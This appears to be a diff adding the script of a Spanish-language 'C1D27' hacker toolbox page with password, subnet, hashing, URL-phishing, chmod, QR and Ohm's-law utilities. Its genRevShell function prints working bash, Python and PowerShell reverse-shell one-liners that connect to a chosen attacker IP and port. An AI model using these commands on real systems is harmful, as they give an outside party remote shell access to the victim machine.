+      let chars = "abcdefghijkmnopqrstuvwxyzABCDEFGHJKLMNPQRSTUVWXYZ";
+      if (document.getElementById("pwd-num").checked) chars += "23456789";
+      if (document.getElementById("pwd-sym").checked) chars += "!@#$%^&*()-_=+[]{}?";
+      const arr = new Uint32Array(len);
+      crypto.getRandomValues(arr);
+      document.getElementById("pwd-out").textContent = Array.from(arr, x => chars[x % chars.length]).join("");
+      assistantMood("^u^", `Contraseña de ${len} caracteres lista.`);
+    }
+
+    // ---------- 2. SUBNET ----------
+    function ipToInt(ip) {
+      const p = ip.trim().split(".").map(Number);
+      if (p.length !== 4 || p.some(n => isNaN(n) || n < 0 || n > 255)) return null;
+      return ((p[0] << 24) | (p[1] << 16) | (p[2] << 8) | p[3]) >>> 0;
+    }
+    function intToIp(i) { return [(i >>> 24) & 255, (i >>> 16) & 255, (i >>> 8) & 255, i & 255].join("."); }
+    function calcSubnet() {
+      beep(580);
+      const ipStr = document.getElementById("ip-input").value;
+      const cidr = parseInt(document.getElementById("cidr-input").value, 10);
+      const ipInt = ipToInt(ipStr);
+      if (ipInt === null || isNaN(cidr) || cidr < 1 || cidr > 30) {
+        document.getElementById("subnet-out").textContent = "IP o CIDR inválido.";
+        return assistantMood(">_<", "Revisa la IP o el prefijo.");
+      }
+      const mask = (0xffffffff << (32 - cidr)) >>> 0;
+      const net = (ipInt & mask) >>> 0;
+      const broad = (net | (~mask >>> 0)) >>> 0;
+      const hosts = Math.pow(2, 32 - cidr) - 2;
+      document.getElementById("subnet-out").textContent =
+        `Máscara      : ${intToIp(mask)}\nRed          : ${intToIp(net)}\nBroadcast    : ${intToIp(broad)}\nRango útil   : ${intToIp(net + 1)} → ${intToIp(broad - 1)}\nHosts útiles : ${hosts.toLocaleString("es-MX")}`;
+      assistantMood("•̀ᴗ•́", `Subred calculada: ${hosts} hosts útiles.`);
+    }
+
+    // ---------- 3. DIAG ----------
+    function runDiag() {
+      beep(600);
+      document.getElementById("diag-out").textContent =
+        `UA         : ${navigator.userAgent}\nPlataforma : ${navigator.platform || "N/A"}\nIdioma     : ${navigator.language}\nPantalla   : ${screen.width}x${screen.height} (DPR ${devicePixelRatio})\nCPU Cores  : ${navigator.hardwareConcurrency || "N/A"}\nOnline     : ${navigator.onLine ? "SÍ" : "NO"}`;
+      assistantMood("c:", "Diagnóstico completado.");
+    }
+    async function fetchPublicIP() {
+      beep(600);
+      const box = document.getElementById("diag-out");
+      box.textContent = "Consultando...";
+      try {
+        const d = await (await fetch("https://api.ipify.org?format=json")).json();
+        box.textContent = `IP Pública: ${d.ip}`;
+        assistantMood("°o°", `Tu IP pública es ${d.ip}.`);
+      } catch {
+        box.textContent = "Error al consultar IP pública.";
+        assistantMood(">_<", "No se pudo consultar la IP.");
+      }
+    }
+
+    // ---------- 4. CRYPTO ----------
+    function encodeB64() {
+      beep(620);
+      try { document.getElementById("crypto-out").textContent = btoa(unescape(encodeURIComponent(document.getElementById("crypto-in").value))); }
+      catch { document.getElementById("crypto-out").textContent = "Error."; }
+    }
+    function decodeB64() {
+      beep(620);
+      try { document.getElementById("crypto-out").textContent = decodeURIComponent(escape(atob(document.getElementById("crypto-in").value.trim()))); }
+      catch { document.getElementById("crypto-out").textContent = "Base64 inválido."; }
+    }
+    async function makeSHA256() {
+      beep(680);
+      const buf = new TextEncoder().encode(document.getElementById("crypto-in").value);
+      const hex = Array.from(new Uint8Array(await crypto.subtle.digest("SHA-256", buf))).map(b => b.toString(16).padStart(2, "0")).join("");
+      document.getElementById("crypto-out").textContent = `SHA-256:\n${hex}`;
+    }
+
+    // ---------- 5. CODE LAB ----------
+    const langData = {
+      python: { name: "Python", ext: "main.py", runCmd: "python3 main.py", sample: 'nombre = "CID"\nprint("Hola desde Python,", nombre)', cheats: [["Imprimir", 'print("Hola")'], ["Input", 'x = input("? ")'], ["For", 'for i in range(5):\n    print(i)'], ["Función", 'def fn(a): return a']] },
+      csharp: { name: "C#", ext: "Program.cs", runCmd: "dotnet run", sample: 'using System;\nclass Program {\n  static void Main() {\n    Console.WriteLine("Hola C# // C1D27");\n  }\n}', cheats: [["Imprimir", 'Console.WriteLine("Hola");'], ["Input", 'var s = Console.ReadLine();'], ["Run", 'dotnet run']] },
+      cpp: { name: "C++", ext: "main.cpp", runCmd: "g++ main.cpp -o main && ./main", sample: '#include <iostream>\nusing namespace std;\nint main() {\n  cout << "Hola C++ // C1D27" << endl;\n  return 0;\n}', cheats: [["Imprimir", 'cout << "Hola" << endl;'], ["Input", 'cin >> x;'], ["Compilar", 'g++ main.cpp -o main']] },
+      html: { name: "HTML", ext: "index.html", runCmd: "live-preview", sample: '<div style="background:#0a0a0d;color:#fcee0a;padding:12px;font-family:monospace;">\n  <h3>C1D27 Live HTML</h3>\n  <button onclick="alert(\'OK\')">Probar</button>\n</div>', cheats: [["Link", '<a href="https://github.com">GitHub</a>'], ["Botón", '<button onclick="alert(1)">OK</button>']] },
+      java: { name: "Java", ext: "Main.java", runCmd: "javac Main.java && java Main", sample: 'public class Main {\n  public static void main(String[] args) {\n    System.out.println("Hola Java // C1D27");\n  }\n}', cheats: [["Imprimir", 'System.out.println("Hola");'], ["Compilar", 'javac Main.java'], ["Ejecutar", 'java Main']] }
+    };
+    let currentLang = "python";
+
+    function selectLang(lang, btn) {
+      currentLang = lang;
+      document.querySelectorAll(".lang-btn").forEach(b => b.classList.remove("active"));
+      if (btn) btn.classList.add("active");
+      const d = langData[lang];
+      document.getElementById("editor-label").textContent = `Editor — ${d.name} (${d.ext})`;
+      document.getElementById("cheat-label").textContent = `Comandos — ${d.name}`;
+      document.getElementById("code-editor").value = d.sample;
+      document.getElementById("html-preview").style.display = lang === "html" ? "block" : "none";
+      const box = document.getElementById("cheat-list");
+      box.innerHTML = "";
+      d.cheats.forEach(([t, c]) => {
+        const div = document.createElement("div");
+        div.className = "cheat-item";
+        div.innerHTML = `<div class="cheat-title">${t}</div><code class="cheat-code"></code><div><button class="mini-btn" type="button">Copiar</button> <button class="mini-btn" type="button">Insertar</button></div>`;
+        div.querySelector(".cheat-code").textContent = c;
+        const bs = div.querySelectorAll(".mini-btn");
+        bs[0].onclick = () => copyTextValue(c);
+        bs[1].onclick = () => { document.getElementById("code-editor").value += "\n" + c; beep(600); };
+        box.appendChild(div);
+      });
+    }
+    function resetSample() { document.getElementById("code-editor").value = langData[currentLang].sample; beep(520); }
+    function termLog(t) { const o = document.getElementById("term-out"); o.textContent += (o.textContent ? "\n" : "") + t; o.scrollTop = o.scrollHeight; }
+    function runCode() {
+      beep(700);
+      const code = document.getElementById("code-editor").value;
+      const d = langData[currentLang];
+      termLog(`\nc1d27@dev:~$ ${d.runCmd}`);
+      if (currentLang === "html") {
+        const f = document.getElementById("html-preview");
+        f.style.display = "block";
+        f.srcdoc = code;
+        return termLog("[OK] HTML renderizado.");
+      }
+      const res = [];
+      let m;
+      const re = currentLang === "python" ? /print\(([^)]+)\)/g
+        : currentLang === "csharp" ? /Console\.WriteLine\(([^)]+)\)/g
+        : currentLang === "cpp" ? /cout\s*<<\s*([^;]+)/g
+        : /System\.out\.println\(([^)]+)\)/g;
+      while ((m = re.exec(code)) !== null) res.push(m[1].replace(/<<\s*endl/g, "").replace(/["']/g, "").trim());
+      termLog(res.length ? res.join("\n") + "\n[Exit 0 - simulado]" : "[Simulador] Sin salida estándar detectada.");
+    }
+    function execTermCmd() {
+      const i = document.getElementById("term-cmd");
+      const c = i.value.trim();
+      i.value = "";
+      if (!c) return;
+      termLog(`c1d27@dev:~$ ${c}`);
+      const l = c.toLowerCase();
+      if (l === "help") termLog("help, run, clear, ls, whoami, cheat");
+      else if (l === "clear") document.getElementById("term-out").textContent = "";
+      else if (l === "run") runCode();
+      else if (l === "ls") termLog("main.py Program.cs main.cpp index.html Main.java");
+      else if (l === "whoami") termLog("cid // C1D27");
+      else if (l === "cheat") langData[currentLang].cheats.forEach(([t, s]) => termLog(`- ${t}: ${s.replace(/\n/g, " ")}`));
+      else termLog(`Comando no reconocido: ${c}`);
+    }
+
+    // ---------- 6. RED & PHISHING ----------
+    function analyzeURL() {
+      beep(620);
+      const raw = document.getElementById("url-check").value.trim();
+      const box = document.getElementById("url-out");
+      try {
+        const u = new URL(raw);
+        const flags = [];
+        if (u.protocol !== "https:") flags.push("⚠ No usa HTTPS");
+        if (/^\d+\.\d+\.\d+\.\d+$/.test(u.hostname)) flags.push("⚠ Usa IP directa en lugar de dominio");
+        if (/bit\.ly|tinyurl|t\.co|rb\.gy/i.test(u.hostname)) flags.push("⚠ Acortador de enlaces");
+        if (u.hostname.split(".").length > 3) flags.push("⚠ Muchos subdominios");
+        if (u.search) flags.push("ℹ Tiene parámetros en la URL");
+        box.textContent = `Protocolo: ${u.protocol}\nDominio  : ${u.hostname}\nRuta     : ${u.pathname}\nAlertas  : ${flags.length ? flags.join(" | ") : "Ninguna alerta obvia ✅"}`;
+        assistantMood(flags.length ? ">_<" : "c:", flags.length ? "Detecté señales sospechosas en esa URL." : "La URL se ve estructuralmente normal.");
+      } catch {
+        box.textContent = "URL inválida (incluye https://).";
+      }
+    }
+    function genRevShell() {
+      beep(660);
+      const ip = document.getElementById("rs-ip").value.trim() || "10.10.14.5";
+      const port = document.getElementById("rs-port").value.trim() || "4444";
+      const t = document.getElementById("rs-type").value;
+      let out = "";
+      if (t === "bash") out = `bash -i >& /dev/tcp/${ip}/${port} 0>&1`;
+      else if (t === "python") out = `python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("${ip}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`;
+      else out = `powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient('${ip}',${port});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r);$s.Write($sb,0,$sb.Length)}"`;
+      document.getElementById("rs-out").textContent = out;
+    }
+
+    // ---------- 7. CONVERSOR & CHMOD ----------
+    function convertNum() {
+      beep(580);
+      const v = document.getElementById("num-val").value.trim();
+      const b = parseInt(document.getElementById("num-base").value, 10);
+      const n = parseInt(v, b);
+      if (isNaN(n)) { document.getElementById("num-out").textContent = "Número inválido para esa base."; return; }
+      document.getElementById("num-out").textContent =
+        `DEC: ${n.toString(10)}\nHEX: 0x${n.toString(16).toUpperCase()}\nBIN: ${n.toString(2)}\nOCT: ${n.toString(8)}`;
+    }
+    function calcChmod() {
+      beep(580);
+      const c = document.getElementById("chmod-in").value.trim();
+      if (!/^[0-7]{3}$/.test(c)) { document.getElementById("chmod-out").textContent = "Usa 3 dígitos entre 0 y 7 (ej: 755)."; return; }
+      const map = ["---", "--x", "-w-", "-wx", "r--", "r-x", "rw-", "rwx"];
+      const sym = c.split("").map(d => map[parseInt(d, 10)]).join("");
+      document.getElementById("chmod-out").textContent = `chmod ${c} archivo\nSimbólico: ${sym}\nDueño: ${map[c[0]]} | Grupo: ${map[c[1]]} | Otros: ${map[c[2]]}`;
+    }
+
+    // ---------- 8. QR ----------
+    function genQR() {
+      beep(640);
+      const txt = document.getElementById("qr-in").value.trim();
+      const box = document.getElementById("qr-out");
+      if (!txt) { box.innerHTML = ""; return; }
+      const url = `https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=${encodeURIComponent(txt)}`;
+      box.innerHTML = `<img src="${url}" alt="Código QR" />`;
+      assistantMood("^u^", "Código QR generado en pantalla.");
+    }
+
+    // ---------- 9. OHM & NOTAS ----------
+    function calcOhm() {
+      beep(580);
+      let v = parseFloat(document.getElementById("ohm-v").value);
+      let i = parseFloat(document.getElementById("ohm-i").value);
+      let r = parseFloat(document.getElementById("ohm-r").value);
+      if (!isNaN(i) && !isNaN(r) && isNaN(v)) v = i * r;
+      else if (!isNaN(v) && !isNaN(r) && isNaN(i)) i = v / r;
+      else if (!isNaN(v) && !isNaN(i) && isNaN(r)) r = v / i;
+      else { document.getElementById("ohm-out").textContent = "Ingresa exactamente 2 valores y deja el tercero vacío."; return; }
+      const p = v * i;
+      document.getElementById("ohm-out").textContent = `V = ${v.toFixed(3)} V\nI = ${i.toFixed(3)} A\nR = ${r.toFixed(3)} Ω\nP = ${p.toFixed(3)} W`;
+    }
+    function saveNotes() { localStorage.setItem("c1d27_notes", document.getElementById("notes-area").value); beep(700); assistantMood("c:", "Notas guardadas en este navegador."); }
+    function clearNotes() { localStorage.removeItem("c1d27_notes"); document.getElementById("notes-area").value = ""; beep(420); }
+
+    window.addEventListener("load", () => {
+      startBoot();
+      selectLang("python", document.querySelector(".lang-btn"));
+      document.getElementById("notes-area").value = localStorage.getItem("c1d27_notes") || "";
+    });
+  </script>
+</body>
+</html>
